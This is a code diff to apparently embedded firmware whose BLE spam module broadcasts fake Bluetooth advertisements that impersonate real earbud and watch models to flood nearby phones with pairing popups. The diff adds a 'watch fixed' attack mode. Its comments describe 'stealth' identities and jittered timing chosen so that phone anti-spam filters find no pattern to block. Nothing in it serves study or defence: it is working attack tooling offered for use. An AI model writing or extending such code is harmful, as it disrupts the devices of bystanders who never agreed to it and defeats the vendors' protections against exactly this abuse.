@@ -233,14 +233,14 @@ static uint8_t  s_vdevAddr[MAX_VDEV][6];
 static uint32_t s_vdevModel[MAX_VDEV];
 static uint8_t  s_vdevCount = 0;
 
-static void buildVirtualDevices(uint8_t k) {
+static void buildVirtualDevices(uint8_t k, const uint32_t* pool, uint16_t poolN) {
     if (k < 1) k = 8;
     if (k > MAX_VDEV) k = MAX_VDEV;
     s_vdevCount = k;
     for (uint8_t i = 0; i < k; i++) {
         for (int b = 0; b < 6; b++) s_vdevAddr[i][b] = rnd8();
         s_vdevAddr[i][5] |= 0xC0;  // random-static (top bits 11); FIXED for the session
-        s_vdevModel[i] = FASTPAIR_REAL[i % COUNTOF(FASTPAIR_REAL)];
+        s_vdevModel[i] = pool[i % poolN];
     }
 }
 
@@ -534,7 +534,7 @@ void BleSpamModule::task(void*) {
         }
 
         // STEALTH mode: cycle persistent stable identities (fixed addr + fixed real model).
-        if (s_attack == ATTACK_FASTPAIR_REAL) {
+        if (s_attack == ATTACK_FASTPAIR_REAL || s_attack == ATTACK_FASTPAIR_WATCH_FIXED) {
             if (s_vdevCount == 0) { vTaskDelay(pdMS_TO_TICKS(50)); continue; }
             // Dwell with JITTER: one identity on air per window, but the window length and the
             // per-ad cadence are randomized so there's no clean period for an anti-spam
@@ -639,10 +639,13 @@ void BleSpamModule::task(void*) {
 
 // ── lifecycle / getters ──────────────────────────────────────────────────────
 bool BleSpamModule::start(uint8_t attack) {
-    if (attack < ATTACK_APPLE || attack > ATTACK_FASTPAIR_WATCH) return false;
+    if (attack < ATTACK_APPLE || attack > ATTACK_FASTPAIR_WATCH_FIXED) return false;
     if (s_running) stop();
     if (SpamModule::isRunning()) SpamModule::stop();   // one BLE broadcaster on the shared radio
-    if (attack == ATTACK_FASTPAIR_REAL) buildVirtualDevices(s_macHold);  // macHold = device count
+    if (attack == ATTACK_FASTPAIR_REAL)                                   // earbud fixed cast
+        buildVirtualDevices(s_macHold, FASTPAIR_REAL, (uint16_t)COUNTOF(FASTPAIR_REAL));
+    if (attack == ATTACK_FASTPAIR_WATCH_FIXED)                            // universal watch fixed cast
+        buildVirtualDevices(s_macHold, FASTPAIR_WATCH, (uint16_t)COUNTOF(FASTPAIR_WATCH));
     if (attack == ATTACK_FASTPAIR_ROLL) {                                // earbud rolling pool
         s_rollPool = ROLL_POOL; s_rollPoolN = (uint16_t)COUNTOF(ROLL_POOL);
         rollInit(s_macHold);                                             // macHold = cast size (<=4)
